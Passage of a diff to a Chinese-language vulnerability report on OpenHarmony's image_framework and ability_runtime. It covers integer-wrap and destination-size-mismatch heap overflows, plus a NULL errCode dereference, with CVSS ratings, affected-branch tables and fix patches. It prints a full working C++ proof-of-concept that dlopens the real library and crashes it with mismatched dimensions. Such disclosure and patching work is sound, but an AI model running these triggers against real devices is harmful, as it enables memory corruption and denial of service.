+        static_cast<void*>(dst.data()), static_cast<uint32_t>(w * hgt * 3u));
+    fflush(stderr);
+    bool ok = fn(srcPtr, yuv, dest, 2 /* ColorSpace::SRGB */);
+    fprintf(stderr, "[run] returned %s\n", ok ? "true" : "false");
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_rgba1010102_budget_wrap/poc.c`；脚本 `tools/harness/repro/image_rgba1010102_budget_wrap/run.sh`。
-
-**运行结果（2026-12-16，真库 libimage_native.z.so）**：
-
-```
-trigger: [run] trigger NV12ToRGBA1010102 w=45761 h=62571 ... midBufferSize=(uint32)(w*h*3)=1
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libohosffmpeg.z.so file offset 0x64fc34
-         llvm-addr2line：yuv2rgb_write_full third_party/ffmpeg/libswscale/output.c:1948
-                        (dest[0] = R >> 22;)，调用帧 yuv2rgb_full_1_c_template output.c:2184
-control: [run] control NV12ToRGBA1010102 w=8 h=8 ... midBufferSize=192
-         [run] returned true，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libimage_native.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/image_rgba1010102_budget_wrap/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_rgba1010102_budget_wrap/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_rgba1010102_budget_wrap/run_gdb.sh  # gdb：libohosffmpeg 0x64fc34 = output.c:1948']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libimage_native.z.so`（图像格式转换）。
-- **影响功能**：`NV12ToRGBA1010102` / `NV21ToRGBA1010102` 及同文件 L235/L479/L517 三处中间缓冲分配。
-- **影响版本**：v5.0 / v5.1 / v6.0 / v7.0 affected；v4.1 无 converter 文件 → not_affected；master 08b939bc 已修复 → fixed。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.3）。整数回绕导致堆越界写（真库 SIGSEGV），触发需极端尺寸元数据。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/innerkitsimpl/converter/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: ✅ fixed（分支实证：该分支基线已含修复）
+
+（本案例 6 分支：affected 4 = 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-四处中间缓冲尺寸先在 64 位/显式溢出检查下计算，再转 `size_t`（与上游 master 修复一致；补丁 `cases/image_rgba1010102_budget_wrap/patch.diff`，镜像 `patches/image_rgba1010102_budget_wrap.patch`）：
+将四处 width*height*bytes 的中间缓冲计算提前用 64 位或显式溢出检查（与 master 08b939bc 一致：`CheckMulOverflow<uint32_t>(w,h,bpp)`，随后 `static_cast<size_t>(w)*h*bpp`），并拒绝超过 PIXEL_MAP_MAX_RAM_SIZE 的结果；不要在 uint32 中先乘后 cast。补丁见 cases/image_rgba1010102_budget_wrap/patch.diff（镜像 patches/image_rgba1010102_budget_wrap.patch，覆盖 L235/L479/L517/L589 四处）。
 
-```cpp
-if (static_cast<uint64_t>(yDInfo.yWidth) * yDInfo.yHeight * BYTES_PER_PIXEL_RGB > PIXEL_MAP_MAX_RAM_SIZE) {
-    return false;
-}
-size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * BYTES_PER_PIXEL_RGB;
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
++++ b/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert_utils.cpp
+@@ -232,7 +232,11 @@
+ static bool P010ToRGBA10101012SoftDecode(const YUVDataInfo &yDInfo, SrcConvertParam &srcParam,
+                                          DestConvertParam &destParam)
+ {
+-    size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * STRIDES_PER_PLANE);
++    if (static_cast<uint64_t>(yDInfo.yWidth) * yDInfo.yHeight * STRIDES_PER_PLANE > PIXEL_MAP_MAX_RAM_SIZE) {
++        IMAGE_LOGE("Invalid intermediate buffer size overflow!");
++        return false;
++    }
++    size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * STRIDES_PER_PLANE;
+     if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+         IMAGE_LOGE("Invalid destination buffer size is 0!");
+         return false;
+@@ -476,7 +480,11 @@
+         IMAGE_LOGE("RGB conversion to YUV failed!");
+         return false;
+     }
+-    size_t midBufferSize = static_cast<size_t>(rgbInfo.width * rgbInfo.height * STRIDES_PER_PLANE);
++    if (static_cast<uint64_t>(rgbInfo.width) * rgbInfo.height * STRIDES_PER_PLANE > PIXEL_MAP_MAX_RAM_SIZE) {
++        IMAGE_LOGE("Invalid intermediate buffer size overflow!");
++        return false;
++    }
++    size_t midBufferSize = static_cast<size_t>(rgbInfo.width) * rgbInfo.height * STRIDES_PER_PLANE;
+     if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+         IMAGE_LOGE("Invalid destination buffer size is 0!");
+         return false;
+@@ -514,7 +522,11 @@
+ static bool RGBA1010102ToP010SoftDecode(const RGBDataInfo &rgbInfo, SrcConvertParam &srcParam,
+                                         DestConvertParam &destParam, DestConvertInfo &destInfo)
+ {
+-    size_t midBufferSize = static_cast<size_t>(rgbInfo.width * rgbInfo.height * STRIDES_PER_PLANE);
++    if (static_cast<uint64_t>(rgbInfo.width) * rgbInfo.height * STRIDES_PER_PLANE > PIXEL_MAP_MAX_RAM_SIZE) {
++        IMAGE_LOGE("Invalid intermediate buffer size overflow!");
++        return false;
++    }
++    size_t midBufferSize = static_cast<size_t>(rgbInfo.width) * rgbInfo.height * STRIDES_PER_PLANE;
+     if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+         IMAGE_LOGE("Invalid destination buffer size is 0!");
+         return false;
+@@ -586,7 +598,11 @@
+ static bool YUVToRGBA1010102SoftDecode(const YUVDataInfo &yDInfo, SrcConvertParam &srcParam,
+                                        DestConvertParam &destParam)
+ {
+-    size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth * yDInfo.yHeight * BYTES_PER_PIXEL_RGB);
++    if (static_cast<uint64_t>(yDInfo.yWidth) * yDInfo.yHeight * BYTES_PER_PIXEL_RGB > PIXEL_MAP_MAX_RAM_SIZE) {
++        IMAGE_LOGE("Invalid intermediate buffer size overflow!");
++        return false;
++    }
++    size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * BYTES_PER_PIXEL_RGB;
+     if (midBufferSize == 0 || midBufferSize > PIXEL_MAP_MAX_RAM_SIZE) {
+         IMAGE_LOGE("Invalid destination buffer size is 0!");
+         return false;
+
 ```
 
 ---
@@ -7118,86 +12173,267 @@ size_t midBufferSize = static_cast<size_t>(yDInfo.yWidth) * yDInfo.yHeight * BYT
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/multimedia/image_framework（libimage_native.z.so） |
-| 源码文件 | frameworks/innerkitsimpl/converter/src/image_format_convert.cpp；image_format_convert_utils.cpp |
-| 关键行号 | `ConvertImageFormat(ConvertDataInfo,DestConvertInfo)` L354-368；`YUVConvert` L279-317；`YuvP010ToYuv` image_format_convert_utils.cpp:738-748（`DestConvertParam destParam = {yDInfo.yWidth, yDInfo.yHeight}`） |
-| CVE 编号 | （新发现；master 08b939bc 仍未修复） |
-| CWE 分类 | CWE-787 / CWE-122（堆越界写） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:H` = 5.3） |
-| 评级依据 | YUVConvert 按 destInfo.width/height=1x1 分配目标缓冲，YuvP010ToYuv 却按源 yuvDataInfo 64x64 写 6144 字节，堆元数据损坏后 sws_freeContext→ff_free_filters→free 崩溃（真库 run_exit=139）；入口未校验目标尺寸一致性，定 Medium 5.3 |
+| 组件 | foundation/multimedia/image_framework |
+| 源码文件 | foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp:279-317（YUVConvert：按 destInfo.width/height 分配；无尺寸一致性校验） |
+| 关键行号 | [279, 368] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-787, CWE-122 |
 
-```cpp
-// image_format_convert.cpp（本地修复前形态）
-uint32_t ImageFormatConvert::ConvertImageFormat(const ConvertDataInfo &srcDataInfo, DestConvertInfo &destInfo)
-{
-    if (!CheckConvertDataInfo(srcDataInfo)) return ERR_IMAGE_INVALID_PARAMETER;
-    if (!IsSupport(destInfo.format)) return ERR_IMAGE_INVALID_PARAMETER;
-    if (IsYUVConvert(srcDataInfo.pixelFormat)) return YUVConvert(srcDataInfo, destInfo); // 无 dest 尺寸校验
-    return RGBConvert(srcDataInfo, destInfo);
+> 源码片段（`foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp:279-317（YUVConvert：按 destInfo.width/height 分配；无尺寸一致性校验）` 关键行号 [279, 368]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+               srcFormat == PixelFormat::YCBCR_P010 || srcFormat == PixelFormat::YCRCB_P010;
+    return ret;
 }
-// YUVConvert：CreateMemory(destInfo.format, destInfo.allocType, {destInfo.width, destInfo.height}, ...)
-// YuvP010ToYuv：DestConvertParam destParam = {yDInfo.yWidth, yDInfo.yHeight};  // 忽略 destInfo 尺寸
+
+uint32_t ImageFormatConvert::YUVConvert(const OHOS::Media::ConvertDataInfo &srcDataInfo,
+                                        OHOS::Media::DestConvertInfo &destInfo)
+{
+    YUVConvertFunction yuvConvertFunction = YUVGetConvertFuncByFormat(srcDataInfo.pixelFormat, destInfo.format);
+    CHECK_ERROR_RETURN_RET_LOG(yuvConvertFunction == nullptr, ERR_IMAGE_INVALID_PARAMETER,
+        "YUVConvert get convert function by format failed!");
+    CHECK_ERROR_RETURN_RET_LOG(srcDataInfo.buffer == nullptr, IMAGE_RESULT_FORMAT_CONVERT_FAILED,
+        "YUVConvert source buffer is null");
+    YUVDataInfo yuvDataInfo = srcDataInfo.yuvDataInfo;
+    int32_t width = srcDataInfo.imageSize.width;
+    int32_t height = srcDataInfo.imageSize.height;
+    if (destInfo.width == 0 || destInfo.height == 0) {
+        destInfo.width = static_cast<uint32_t>(width);
+        destInfo.height = static_cast<uint32_t>(height);
+    }
+    if (yuvDataInfo.yWidth == 0 || yuvDataInfo.yHeight == 0 || yuvDataInfo.uvWidth == 0 || yuvDataInfo.uvHeight == 0) {
+        yuvDataInfo.yWidth = static_cast<uint32_t>(width);
+        yuvDataInfo.yHeight = static_cast<uint32_t>(height);
+        yuvDataInfo.uvWidth = static_cast<uint32_t>((width + 1) / NUM_2);
+        yuvDataInfo.uvHeight = static_cast<uint32_t>((height + 1) / NUM_2);
+    }
+    YUVStrideInfo dstStrides;
+    auto m = CreateMemory(destInfo.format, destInfo.allocType, {destInfo.width, destInfo.height}, dstStrides);
+    CHECK_ERROR_RETURN_RET_LOG(m == nullptr, ERR_IMAGE_INVALID_PARAMETER, "YUVConvert create memory failed!");
+    destInfo.context = m->extend.data;
+    destInfo.yStride = dstStrides.yStride;
+    destInfo.uvStride = dstStrides.uvStride;
+    destInfo.yOffset = dstStrides.yOffset;
+    destInfo.uvOffset = dstStrides.uvOffset;
+    destInfo.buffer = reinterpret_cast<uint8_t *>(m->data.data);
+    destInfo.bufferSize = GetBufferSizeByFormat(destInfo.format, {destInfo.width, destInfo.height});
+
+    if (!yuvConvertFunction(srcDataInfo.buffer, yuvDataInfo, destInfo, srcDataInfo.colorSpace)) {
+        IMAGE_LOGE("YUVConvert format convert failed!");
+        m->Release();
+        return IMAGE_RESULT_FORMAT_CONVERT_FAILED;
+    }
+    return SUCCESS;
+}
+
+uint32_t ImageFormatConvert::RGBConvert(const OHOS::Media::ConvertDataInfo &srcDataInfo,
+                                        OHOS::Media::DestConvertInfo &destInfo)
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-`ImageFormatConvert::ConvertImageFormat(const ConvertDataInfo&, DestConvertInfo&)` 校验源缓冲、源格式与目标格式后，对 YUV 源调用 `YUVConvert`；`YUVConvert` 用调用方提供的 `destInfo.width/height` 通过 `CreateMemory` 分配目标缓冲并把 `destInfo.bufferSize` 设为该尺寸对应大小。对 `YCBCR_P010 → NV12`，转换函数 `NV12P010ToNV12` → `YuvP010ToYuv` 却用 `DestConvertParam destParam = {yDInfo.yWidth, yDInfo.yHeight}`（由源 imageSize/yuvDataInfo 决定）计算目的 stride 与 second slice 偏移，`SoftDecode` 将完整 64×64 P010（6144 字节 NV12）写入仅 1×1（约 2–4 字节）的分配，冲毁堆元数据；随后 `sws_freeContext → ff_free_filters → free` 检测到损坏并 SIGSEGV。`YuvP010ToRGB10`、`RGBToYuvP010` 等以源尺寸构造 destParam 的路径同样存在该不一致。
+YUVConvert 填充 yuvDataInfo（字段为 0 时取源 imageSize）后，用 `CreateMemory(destInfo.format, destInfo.allocType, {destInfo.width, destInfo.height}, ...)` 分配目标缓冲，只把 destInfo.width/height=1x1 传给分配器；随后 `yuvConvertFunction(...)` 走 ImageFormatConvertUtils::NV12P010ToNV12 → YuvP010ToYuv，其 `DestConvertParam destParam = {yDInfo.yWidth, yDInfo.yHeight}`（64x64）并以此计算目的 slice/stride，调用 SoftDecode 将 64×64 P010（6144 字节 NV12）写入 1×1 目标分配，造成堆越界写；ConvertImageFormat 入口仅校验源 bufferSize 与 dest format，未校验 destInfo 与 yuvDataInfo/源尺寸关系。同路径 YuvP010ToRGB10 与 RGBToYuvP010 等以源尺寸构造 destParam 的转换同样受影响。master 08b939bc 的 ConvertImageFormat/YUVConvert 仍无此校验。
 
-**前置条件（如实说明）**：需直接调用导出 API 并传入与源尺寸不一致的 `destInfo.width/height`（例如 1×1）；正常 PixelMap 转换路径内部把 dest 尺寸设为源尺寸故不触发。影响为堆越界写/崩溃，按 Medium 5.3 计。
+**触发条件**：调用 ImageFormatConvert::ConvertImageFormat(ConvertDataInfo{buffer=12288B P010, bufferSize=12288, imageSize=64x64, pixelFormat=YCBCR_P010, yuvDataInfo{yWidth=64,yHeight=64,uvWidth=32,uvHeight=32,yStride=64,uvStride=64,uvOffset=4096}}, DestConvertInfo{width=1,height=1,format=NV12,allocType=0})。对照：dest 64x64 返回 0。
 
-**上游状态**：v5.0/v5.1 的 `ConvertImageFormat(ConvertDataInfo,...)` 走 RGB `cvtFuncMap`（无 `YUVConvert`，无 `YCBCR_P010→NV12` 映射），不受影响；v6.0（bb307c2d）、v7.0（a495bcfa）、master（08b939bc）引入/保留 `YUVConvert` 且无目标尺寸一致性校验，仍未修复。
+**影响路径**：ImageFormatConvert::ConvertImageFormat(const ConvertDataInfo&, DestConvertInfo&)（L354）→ YUVConvert（L279）→ NV12P010ToNV12 → YuvP010ToYuv（image_format_convert_utils.cpp:738）
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/image_convert_dest_size_mismatch_p010/poc.c） */
-ConvertDataInfo src = { .buffer=srcP010, .bufferSize=12288, .imageSize={64,64},
-    .pixelFormat=YCBCR_P010, .yuvDataInfo={ .yWidth=64,.yHeight=64,.uvWidth=32,.uvHeight=32,
-    .yStride=64,.uvStride=64,.uvOffset=4096 } };
-DestConvertInfo dest = { .width=1, .height=1, .format=NV12 };
-ImageFormatConvert::ConvertImageFormat(src, dest);  /* 目标 1x1 分配被 64x64 写入冲毁 */
+/* Real-library client for ImageFormatConvert::ConvertImageFormat P010->NV12
+ * destination dimension mismatch (heap buffer overflow write).
+ *
+ * Target: real libimage_native.z.so
+ *   OHOS::Media::ImageFormatConvert::ConvertImageFormat(
+ *       const ConvertDataInfo& src, DestConvertInfo& dest)
+ *   source PixelFormat::YCBCR_P010 64x64 -> destination PixelFormat::NV12
+ *
+ * YUVConvert allocates dest.buffer from dest.width x dest.height (1x1 here,
+ * ~2 bytes) but YuvP010ToYuv builds DestConvertParam from yuvDataInfo.yWidth/
+ * yHeight (64x64) and swscale writes the full NV12 frame (6144 bytes) into
+ * the tiny allocation.
+ *
+ *   ./client <lib> control  -> dest 64x64, returns 0
+ *   ./client <lib> trigger  -> dest 1x1 with 64x64 P010 source
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+#include <vector>
+
+struct Size {
+    int32_t width;
+    int32_t height;
+};
+
+struct YUVDataInfo {
+    Size imageSize;
+    uint32_t yWidth;
+    uint32_t yHeight;
+    uint32_t uvWidth;
+    uint32_t uvHeight;
+    uint32_t yStride;
+    uint32_t uStride;
+    uint32_t vStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uOffset;
+    uint32_t vOffset;
+    uint32_t uvOffset;
+};
+
+struct ConvertDataInfo {
+    uint8_t* buffer;
+    size_t bufferSize;
+    Size imageSize;
+    int32_t pixelFormat;
+    int32_t colorSpace;
+    YUVDataInfo yuvDataInfo;
+    uint32_t stride;
+};
+
+struct YUVConvertColorSpaceDetails {
+    uint8_t srcRange;
+    uint8_t dstRange;
+    int32_t srcYuvConversion;
+    int32_t dstYuvConversion;
+};
+
+struct DestConvertInfo {
+    uint32_t width;
+    uint32_t height;
+    int32_t format;
+    int32_t allocType;
+    uint8_t* buffer;
+    uint32_t bufferSize;
+    uint32_t yStride;
+    uint32_t uvStride;
+    uint32_t yOffset;
+    uint32_t uvOffset;
+    void* context;
+    YUVConvertColorSpaceDetails yuvConvertCSDetails;
+};
+
+using ConvertFn = uint32_t (*)(const ConvertDataInfo&, DestConvertInfo&);
+
+static const char* kSym =
+    "_ZN4OHOS5Media18ImageFormatConvert18ConvertImageFormatERKNS0_15ConvertDataInfoERNS0_15DestConvertInfoE";
+
+int main(int argc, char **argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void *h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto fn = reinterpret_cast<ConvertFn>(dlsym(h, kSym));
+    if (fn == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+
+    const uint32_t sw = 64, sh = 64;
+    std::vector<uint8_t> src(sw * sh * 3, 0x40); /* P010: 2 bytes/sample -> 12288 */
+    ConvertDataInfo info = {};
+    info.buffer = src.data();
+    info.bufferSize = src.size();
+    info.imageSize = { static_cast<int32_t>(sw), static_cast<int32_t>(sh) };
+    info.pixelFormat = 11; /* PixelFormat::YCBCR_P010 */
+    info.colorSpace = 2;   /* ColorSpace::SRGB */
+    info.yuvDataInfo.imageSize = { static_cast<int32_t>(sw), static_cast<int32_t>(sh) };
+    info.yuvDataInfo.yWidth = sw;
+    info.yuvDataInfo.yHeight = sh;
+    info.yuvDataInfo.uvWidth = (sw + 1) / 2;
+    info.yuvDataInfo.uvHeight = (sh + 1) / 2;
+    info.yuvDataInfo.yStride = sw;
+    info.yuvDataInfo.uvStride = sw;
+    info.yuvDataInfo.yOffset = 0;
+    info.yuvDataInfo.uvOffset = sw * sh;
+
+    DestConvertInfo dest = {};
+    dest.width = control ? sw : 1;
+    dest.height = control ? sh : 1;
+    dest.format = 9; /* PixelFormat::NV12 */
+    dest.allocType = 0;
+    fprintf(stderr, "[run] %s ConvertImageFormat src=64x64 P010 dest=%ux%u NV12\n",
+        control ? "control" : "trigger", dest.width, dest.height);
+    fflush(stderr);
+    uint32_t ret = fn(info, dest);
+    fprintf(stderr, "[run] returned %u dest.buffer=%p dest.bufferSize=%u\n", ret,
+        static_cast<void*>(dest.buffer), dest.bufferSize);
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/image_convert_dest_size_mismatch_p010/poc.c`；脚本 `tools/harness/repro/image_convert_dest_size_mismatch_p010/run.sh`。
-
-**运行结果（2026-12-16，真库 libimage_native.z.so）**：
-
-```
-trigger: [run] trigger ConvertImageFormat src=64x64 P010 dest=1x1 NV12
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libc.so offset 0xced5d (get_meta/__libc_free)
-         frame #2 libohosffmpeg.z.so offset 0x669e7f = ff_free_filters libswscale/slice.c:393
-               caller sws_freeContext libswscale/utils.c:2533
-control: [run] control ConvertImageFormat src=64x64 P010 dest=64x64 NV12
-         [run] returned 0 dest.bufferSize=6144，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/multimedia/image_framework/libimage_native.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/image_convert_dest_size_mismatch_p010/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/image_convert_dest_size_mismatch_p010/run.sh      # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/image_convert_dest_size_mismatch_p010/run_gdb.sh  # gdb：libohosffmpeg 0x669e7f = swscale slice.c:393 (sws_freeContext)']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/multimedia/image_framework` 的 `libimage_native.z.so`（ImageFormatConvert）。
-- **影响功能**：`ConvertImageFormat(ConvertDataInfo, DestConvertInfo)` 的 YUV P010 / RGB→P010 等以源尺寸写目的的转换路径。
-- **影响版本**：v6.0 / v7.0 / master affected；v4.1 无 converter；v5.0 / v5.1 该入口无 YUVConvert 且无 P010→NV12 映射 → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.3）。目标尺寸未校验导致堆越界写（真库 SIGSEGV）。
+**影响的代码模块**：foundation/multimedia/image_framework
+
+**影响的功能模块**：foundation/multimedia/image_framework · frameworks/innerkitsimpl/converter/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 08b939bce6fc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 3 = 运行实证 1 + 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `ConvertImageFormat(ConvertDataInfo, DestConvertInfo)` 入口按源尺寸补齐/校验 `destInfo.width/height`（不一致即返回 `ERR_IMAGE_INVALID_PARAMETER`），或统一让 P010 转换函数按 `destInfo.width/height` 构造 `DestConvertParam`（补丁 `cases/image_convert_dest_size_mismatch_p010/patch.diff`，镜像 `patches/image_convert_dest_size_mismatch_p010.patch`）：
+在 ConvertImageFormat(ConvertDataInfo,DestConvertInfo) 入口补齐目标尺寸约定：destInfo.width/height 为 0 时按源 imageSize 填充，非 0 且小于/不等于源尺寸时拒绝（或让 YuvP010ToYuv/YuvP010ToRGB10/RGBToYuvP010 统一用 destInfo.width/height 构造 DestConvertParam 并保证分配尺寸一致）。补丁见 cases/image_convert_dest_size_mismatch_p010/patch.diff（镜像 patches/image_convert_dest_size_mismatch_p010.patch）。
 
-```cpp
-if (destInfo.width == 0 || destInfo.height == 0) {
-    destInfo.width = static_cast<uint32_t>(srcDataInfo.imageSize.width);
-    destInfo.height = static_cast<uint32_t>(srcDataInfo.imageSize.height);
-}
-if (destInfo.width != static_cast<uint32_t>(srcDataInfo.imageSize.width) ||
-    destInfo.height != static_cast<uint32_t>(srcDataInfo.imageSize.height)) {
-    return ERR_IMAGE_INVALID_PARAMETER;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp
++++ b/foundation/multimedia/image_framework/frameworks/innerkitsimpl/converter/src/image_format_convert.cpp
+@@ -361,6 +361,16 @@
+         IMAGE_LOGE("destination format is not support or invalid");
+         return ERR_IMAGE_INVALID_PARAMETER;
+     }
++    if (destInfo.width == 0 || destInfo.height == 0) {
++        destInfo.width = static_cast<uint32_t>(srcDataInfo.imageSize.width);
++        destInfo.height = static_cast<uint32_t>(srcDataInfo.imageSize.height);
++    }
++    if (destInfo.width != static_cast<uint32_t>(srcDataInfo.imageSize.width) ||
++        destInfo.height != static_cast<uint32_t>(srcDataInfo.imageSize.height)) {
++        IMAGE_LOGE("destination size mismatch: %{public}u x %{public}u vs %{public}d x %{public}d",
++            destInfo.width, destInfo.height, srcDataInfo.imageSize.width, srcDataInfo.imageSize.height);
++        return ERR_IMAGE_INVALID_PARAMETER;
++    }
+     if (IsYUVConvert(srcDataInfo.pixelFormat)) {
+         return YUVConvert(srcDataInfo, destInfo);
+     }
+
 ```
 
 ---
-
 
 ## ability-cj-context-null-errptr
 
@@ -7205,85 +12441,309 @@ if (destInfo.width != static_cast<uint32_t>(srcDataInfo.imageSize.width) ||
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/ability/ability_runtime（CJ Ability FFI 库 libcj_ability_ffi.z.so） |
-| 源码文件 | frameworks/cj/ffi/cj_application_context_ffi.cpp |
-| 关键行号 | `FfiCJApplicationContextSetColorMode` L162-171（L167 `*errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;`）；同文件 14 个带 `int32_t *errCode` 的导出入口、16 处写点（L69/81/92/109/120/134/143/155/167/205/210/216/237/248/259/265/276/287 中的对应分支） |
-| CVE 编号 | （新发现；master 4ae23f04 仍无修复） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 14 个 ApplicationContext FFI 入口在 `FFIData::GetData` 返回 nullptr 的错误分支直接写 `*errCode`（401），入口不判 errCode 为空；传 id=-1、errCode=NULL 于 L167 写地址 0 SIGSEGV（真库 run_exit=139）；影响限调用进程 |
+| 组件 | foundation/ability/ability_runtime |
+| 源码文件 | foundation/ability/ability_runtime/frameworks/cj/ffi/cj_application_context_ffi.cpp:162-171（FfiCJApplicationContextSetColorMode：L167 `*errCode = ...` 无判空） |
+| 关键行号 | [162, 171] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
 
-```cpp
-// cj_application_context_ffi.cpp（本地修复前形态，L162-171）
+> 源码片段（`foundation/ability/ability_runtime/frameworks/cj/ffi/cj_application_context_ffi.cpp:162-171（FfiCJApplicationContextSetColorMode：L167 `*errCode = ...` 无判空）` 关键行号 [162, 171]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    auto languageString = std::string(language);
+    context->OnSetLanguage(languageString);
+}
+
 void FfiCJApplicationContextSetColorMode(int64_t id, int32_t colorMode, int32_t *errCode)
 {
     auto context = FFI::FFIData::GetData<CJApplicationContext>(id);
     if (context == nullptr) {
         TAG_LOGE(AAFwkTag::CONTEXT, "null context");
-        *errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;  // L167 未判 errCode 即解引用
+        *errCode = ERR_ABILITY_RUNTIME_EXTERNAL_INVALID_PARAMETER;
         return;
     }
     context->OnSetColorMode(colorMode);
 }
+
+CjAppProcessState ConvertToJsAppProcessState(const AppExecFwk::AppProcessState &appProcessState, const bool &isFocused)
+{
+    CjAppProcessState processState;
+
 ```
 
 ### 2. 漏洞详细描述
 
